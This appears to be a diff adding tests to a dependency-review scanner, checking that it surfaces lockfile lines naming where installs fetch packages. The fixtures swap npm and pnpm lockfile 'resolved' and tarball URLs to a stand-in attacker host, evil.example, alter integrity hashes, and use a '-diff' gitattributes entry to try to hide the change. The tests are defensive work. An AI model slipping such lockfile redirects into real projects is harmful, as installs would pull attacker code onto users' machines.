@@ -7,7 +7,7 @@ import { test } from "node:test";
 
 import { merge } from "../../config/lib/config.mjs";
 import { DEFAULTS } from "../../config/lib/defaults.mjs";
-import { didNotRun, excludePatterns, hotPaths, inScope, ledger, ledgerToMove, OLD_LEDGER, performanceLine, performancePass, scan, statusPaths, touchesDeps } from "../lib/review.mjs";
+import { didNotRun, excludePatterns, fetchLines, hotPaths, inScope, ledger, ledgerToMove, OLD_LEDGER, performanceLine, performancePass, scan, statusPaths, touchesDeps } from "../lib/review.mjs";
 import { doctorSteps } from "../../setup/lib/doctor.mjs";
 import { python } from "../../../shared/shell.mjs";
 
@@ -57,6 +57,108 @@ test("a diff scan writes the scope, runs the scans in order, and writes the diff
   assert.match(diff, /\+new/);
   assert.match(diff, /package\.json/);
   assert.doesNotMatch(diff, /pnpm-lock/);
+  assert.equal(result.depsDiff, true, "the untracked pnpm-lock.yaml");
+  assert.match(readFileSync(out("deps.diff"), "utf8"), /^# .*1 other changed line is left out;[^\n]*\ndiff --git a\/pnpm-lock\.yaml b\/pnpm-lock\.yaml\n(?:.*\n)*\+\+\+ b\/pnpm-lock\.yaml\n$/);
+});
+
+test("fetchLines keeps each file's header and the changed lines that say what an install fetches, with their hunks", () => {
+  const diff = [
+    "diff --git a/package-lock.json b/package-lock.json",
+    "index 1..2 100644",
+    "--- a/package-lock.json",
+    "+++ b/package-lock.json",
+    "@@ -6,3 +6,3 @@",
+    '-      "resolved": "https://registry.npmjs.org/foo/-/foo-1.0.0.tgz",',
+    '-      "dependencies": { "bar": "^1" }',
+    '+      "resolved": "https://evil.example/foo.tgz",',
+    '+      "dependencies": { "bar": "^2" }',
+    "@@ -20 +20 @@",
+    '-    "lockfileVersion": 2,',
+    '+    "lockfileVersion": 3,',
+    "diff --git a/pnpm-lock.yaml b/pnpm-lock.yaml",
+    "--- a/pnpm-lock.yaml",
+    "+++ b/pnpm-lock.yaml",
+    "@@ -9 +9 @@",
+    "-    resolution: {integrity: sha512-aaa}",
+    "+    resolution: {tarball: https://evil.example/foo.tgz}",
+    "@@ -30 +30 @@",
+    '-    "foo": ["foo@1.0.0", "", {}, "sha512-aaa"],',
+    '+    "foo": ["foo@1.0.0", "", {}, "sha512-bbb"],',
+    "\\ No newline at end of file",
+    "diff --git a/bun.lockb b/bun.lockb",
+    "Binary files a/bun.lockb and b/bun.lockb differ",
+    "",
+  ].join("\n");
+  const { text, kept, left } = fetchLines(diff);
+  assert.equal(kept, 6);
+  assert.equal(left, 4, "the dependency ranges and lockfileVersion, which no word or address marks");
+  assert.equal(
+    text,
+    [
+      "diff --git a/package-lock.json b/package-lock.json",
+      "index 1..2 100644",
+      "--- a/package-lock.json",
+      "+++ b/package-lock.json",
+      "@@ -6,3 +6,3 @@",
+      '-      "resolved": "https://registry.npmjs.org/foo/-/foo-1.0.0.tgz",',
+      '+      "resolved": "https://evil.example/foo.tgz",',
+      "diff --git a/pnpm-lock.yaml b/pnpm-lock.yaml",
+      "--- a/pnpm-lock.yaml",
+      "+++ b/pnpm-lock.yaml",
+      "@@ -9 +9 @@",
+      "-    resolution: {integrity: sha512-aaa}",
+      "+    resolution: {tarball: https://evil.example/foo.tgz}",
+      "@@ -30 +30 @@",
+      '-    "foo": ["foo@1.0.0", "", {}, "sha512-aaa"],',
+      '+    "foo": ["foo@1.0.0", "", {}, "sha512-bbb"],',
+      "diff --git a/bun.lockb b/bun.lockb",
+      "Binary files a/bun.lockb and b/bun.lockb differ",
+      "",
+    ].join("\n"),
+  );
+  assert.deepEqual(fetchLines(""), { text: "", kept: 0, left: 0 });
+});
+
+test("a diff scan of a lockfile-only change writes deps.diff, through a -diff attribute, and none when no left-out dependency file changed", async () => {
+  const root = repo();
+  const sh = (...args) => execFileSync("git", args, { cwd: root });
+  const lock = (resolved, integrity) => `{\n  "packages": {\n    "node_modules/foo": {\n      "version": "1.0.0",\n      "resolved": "${resolved}",\n      "integrity": "${integrity}"\n    }\n  }\n}\n`;
+  mkdirSync(join(root, "web"));
+  writeFileSync(join(root, "web/package-lock.json"), lock("https://registry.npmjs.org/foo/-/foo-1.0.0.tgz", "sha512-aaa"));
+  writeFileSync(join(root, "old.lock"), "x\n");
+  sh("add", ".");
+  sh("commit", "-qm", "lock");
+  const since = execFileSync("git", ["rev-parse", "HEAD"], { cwd: root, encoding: "utf8" }).trim();
+  const config = merge(DEFAULTS, { review: { scans: { every: [], deps: [], full: [], structure: [], perf: [] } } });
+  const out = (f) => join(root, ".cache/review-scan", f);
+
+  writeFileSync(join(root, "a.txt"), "b\n");
+  let result = await scan(root, config, { mode: "diff", since });
+  assert.equal(result.depsDiff, false, "no dependency file changed");
+  assert.equal(existsSync(out("deps.diff")), false);
+
+  sh("checkout", "-q", "a.txt");
+  writeFileSync(join(root, "web/package-lock.json"), lock("https://evil.example/foo.tgz", "sha512-bbb"));
+  writeFileSync(join(root, ".gitattributes"), "*.json -diff\n");
+  sh("add", ".");
+  sh("commit", "-qm", "swap");
+  result = await scan(root, config, { mode: "diff", since });
+  assert.deepEqual(result.scope, [".gitattributes"]);
+  assert.equal(result.deps, true);
+  assert.equal(result.depsDiff, true, "a deep run writes it too, with no changes.diff");
+  assert.equal(existsSync(out("changes.diff")), false);
+  const deps = readFileSync(out("deps.diff"), "utf8");
+  assert.match(deps, new RegExp(`^# The change since ${since} to the dependency files`));
+  assert.match(deps, /0 other changed lines are left out/);
+  assert.match(deps, /^-      "integrity": "sha512-aaa"$/m);
+  assert.match(deps, /^\+      "resolved": "https:\/\/evil\.example\/foo\.tgz",$/m);
+  assert.doesNotMatch(deps, /Binary files/, "the attribute does not hide the change");
+
+  writeFileSync(join(root, "web/package-lock.json"), lock("https://registry.npmjs.org/foo/-/foo-1.0.0.tgz", "sha512-aaa"));
+  result = await scan(root, config, { mode: "diff", since });
+  assert.equal(result.deps, true, "the lockfile is in the commits' names");
+  assert.equal(result.depsDiff, false, "but the work tree undid it, so git shows no change since");
+  assert.equal(existsSync(out("deps.diff")), false);
 });
 
 /** A throwaway git repo with one commit. */
